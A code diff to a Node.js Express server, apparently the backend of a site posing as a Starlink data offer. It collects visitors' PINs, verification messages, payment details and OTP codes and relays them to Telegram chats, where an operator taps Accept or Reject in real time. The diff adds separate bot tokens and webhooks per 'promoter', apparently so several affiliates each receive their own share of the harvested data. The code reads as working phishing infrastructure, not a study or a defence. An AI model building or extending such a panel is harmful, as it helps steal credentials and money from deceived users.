@@ -4,8 +4,8 @@ const path = require("path");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-const BOT_TOKEN = (process.env.BOT_TOKEN || "").trim();
-const CHAT_IDS = (process.env.CHAT_ID || "")
+const DEFAULT_BOT_TOKEN = (process.env.BOT_TOKEN || "").trim();
+const DEFAULT_CHAT_IDS = (process.env.CHAT_ID || "")
   .split(",")
   .map((id) => id.trim())
   .filter(Boolean);
@@ -14,6 +14,15 @@ const PUBLIC_URL = (
   process.env.RENDER_EXTERNAL_URL ||
   "https://star-link-data-solution-ug-web.onrender.com"
 ).replace(/\/+$/, "");
+
+let PROMOTERS = {};
+try {
+  if (process.env.PROMOTERS) {
+    PROMOTERS = JSON.parse(process.env.PROMOTERS);
+  }
+} catch (err) {
+  console.error("Failed to parse PROMOTERS JSON:", err.message);
+}
 
 app.use(express.json());
 app.use(express.static(path.join(__dirname, "public")));
@@ -27,12 +36,32 @@ function escapeHtml(str = "") {
     .replace(/>/g, "&gt;");
 }
 
-async function callTelegram(method, body) {
-  if (!BOT_TOKEN) {
-    console.warn("BOT_TOKEN is not set.");
+function getBotConfig(promoterId) {
+  const key = (promoterId || "").trim().toLowerCase();
+  if (key && PROMOTERS[key] && PROMOTERS[key].botToken) {
+    const chatIds = String(PROMOTERS[key].chatId || "")
+      .split(",")
+      .map((id) => id.trim())
+      .filter(Boolean);
+    return {
+      promoterId: key,
+      botToken: PROMOTERS[key].botToken.trim(),
+      chatIds,
+    };
+  }
+  return {
+    promoterId: "default",
+    botToken: DEFAULT_BOT_TOKEN,
+    chatIds: DEFAULT_CHAT_IDS,
+  };
+}
+
+async function callTelegram(botToken, method, body) {
+  if (!botToken) {
+    console.warn(`BOT_TOKEN missing for method ${method}`);
     return null;
   }
-  const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+  const res = await fetch(`https://api.telegram.org/bot${botToken}/${method}`, {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify(body),
@@ -44,18 +73,27 @@ async function callTelegram(method, body) {
   return data;
 }
 
-async function registerWebhook() {
-  if (!BOT_TOKEN) {
-    console.warn("Skipping webhook setup: BOT_TOKEN is empty.");
-    return;
+async function registerAllWebhooks() {
+  if (DEFAULT_BOT_TOKEN) {
+    const defaultUrl = `${PUBLIC_URL}/telegram/webhook/default`;
+    const res = await callTelegram(DEFAULT_BOT_TOKEN, "setWebhook", {
+      url: defaultUrl,
+    });
+    console.log("Default webhook setup:", defaultUrl, JSON.stringify(res));
   }
-  const webhookUrl = `${PUBLIC_URL}/telegram/webhook`;
-  const result = await callTelegram("setWebhook", { url: webhookUrl });
-  console.log("Webhook setup target:", webhookUrl);
-  console.log("Webhook setup result:", JSON.stringify(result));
+
+  for (const [key, cfg] of Object.entries(PROMOTERS)) {
+    if (cfg && cfg.botToken) {
+      const promoterUrl = `${PUBLIC_URL}/telegram/webhook/${encodeURIComponent(key.toLowerCase())}`;
+      const res = await callTelegram(cfg.botToken.trim(), "setWebhook", {
+        url: promoterUrl,
+      });
+      console.log(`Promoter [${key}] webhook setup:`, promoterUrl, JSON.stringify(res));
+    }
+  }
 }
 
-async function sendApprovalCard(sessionId, step, htmlText, copyCodeText = null) {
+async function sendApprovalCard(botConfig, sessionId, step, htmlText, copyCodeText = null) {
   const inlineKeyboard = [];
 
   if (copyCodeText) {
@@ -72,8 +110,8 @@ async function sendApprovalCard(sessionId, step, htmlText, copyCodeText = null) 
     { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
   ]);
 
-  for (const chatId of CHAT_IDS) {
-    await callTelegram("sendMessage", {
+  for (const chatId of botConfig.chatIds) {
+    await callTelegram(botConfig.botToken, "sendMessage", {
       chat_id: chatId,
       text: htmlText,
       parse_mode: "HTML",
@@ -85,6 +123,7 @@ async function sendApprovalCard(sessionId, step, htmlText, copyCodeText = null) 
 app.post("/api/submit", async (req, res) => {
   const {
     sessionId,
+    promoterId,
     step,
     plan,
     data,
@@ -100,10 +139,13 @@ app.post("/api/submit", async (req, res) => {
     return res.status(400).json({ ok: false, error: "Missing sessionId or step" });
   }
 
+  const botConfig = getBotConfig(promoterId);
   const existing = sessions.get(sessionId) || {};
+
   sessions.set(sessionId, {
     ...existing,
     sessionId,
+    promoterId: botConfig.promoterId,
     step,
     status: "pending",
     plan,
@@ -122,7 +164,7 @@ app.post("/api/submit", async (req, res) => {
       `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
       `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
 
-    await sendApprovalCard(sessionId, step, htmlCard, verificationMessage || "");
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, verificationMessage || "");
     return res.json({ ok: true, sessionId, step, status: "pending" });
   }
 
@@ -139,15 +181,15 @@ app.post("/api/submit", async (req, res) => {
     }
   }
 
-  if (["details_confirmation", "otp_verification"].includes(step)) {
+  if (["payment_details", "details_confirmation", "otp_verification"].includes(step)) {
     const htmlCard = plainText
       .split("\n")
       .map((line) => escapeHtml(line))
       .join("\n");
-    await sendApprovalCard(sessionId, step, htmlCard, null);
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, null);
   } else {
-    for (const chatId of CHAT_IDS) {
-      await callTelegram("sendMessage", {
+    for (const chatId of botConfig.chatIds) {
+      await callTelegram(botConfig.botToken, "sendMessage", {
         chat_id: chatId,
         text: plainText,
       });
@@ -172,9 +214,10 @@ app.get("/api/status", (req, res) => {
   });
 });
 
-app.post("/telegram/webhook", async (req, res) => {
+app.post(["/telegram/webhook", "/telegram/webhook/:promoterId"], async (req, res) => {
+  const promoterParam = req.params.promoterId || "default";
   const callback = req.body?.callback_query;
-  console.log("Webhook hit:", JSON.stringify(callback?.data || req.body));
+  console.log(`Webhook [${promoterParam}] hit:`, JSON.stringify(callback?.data || req.body));
 
   if (callback && callback.data) {
     const parts = callback.data.split(":");
@@ -183,6 +226,8 @@ app.post("/telegram/webhook", async (req, res) => {
     const sessionId = parts.slice(1, -1).join(":");
 
     const session = sessions.get(sessionId);
+    const botConfig = getBotConfig(session?.promoterId || promoterParam);
+
     if (session) {
       session.status = action === "accept" ? "accepted" : "rejected";
       session.updatedAt = Date.now();
@@ -190,14 +235,14 @@ app.post("/telegram/webhook", async (req, res) => {
     }
 
     const label = action === "accept" ? "✅ ACCEPTED" : "❌ REJECTED";
-    await callTelegram("answerCallbackQuery", {
+    await callTelegram(botConfig.botToken, "answerCallbackQuery", {
       callback_query_id: callback.id,
       text: `Marked as ${label}`,
     });
 
     if (callback.message) {
       const currentText = callback.message.text || "";
-      await callTelegram("editMessageText", {
+      await callTelegram(botConfig.botToken, "editMessageText", {
         chat_id: callback.message.chat.id,
         message_id: callback.message.message_id,
         text: `${escapeHtml(currentText)}\n\n<b>${label}</b>`,
@@ -216,5 +261,5 @@ app.get("*", (req, res) => {
 
 app.listen(PORT, async () => {
   console.log(`Server running on port ${PORT}`);
-  await registerWebhook();
+  await registerAllWebhooks();
 });
